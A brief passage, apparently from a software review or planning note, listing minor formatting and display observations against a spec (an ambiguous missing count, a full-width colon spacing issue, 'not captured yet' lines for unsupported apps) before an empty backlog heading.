plus 1 missing, which a reader could take either way; the CJK full-width colon is followed by an ASCII space; and hidden or unsupported apps such as Claude Desktop on Linux still get a 'not captured yet' line, which the spec does not ask to filter.
 
 ## Backlog for a following phase (accepted, not scheduled)
 
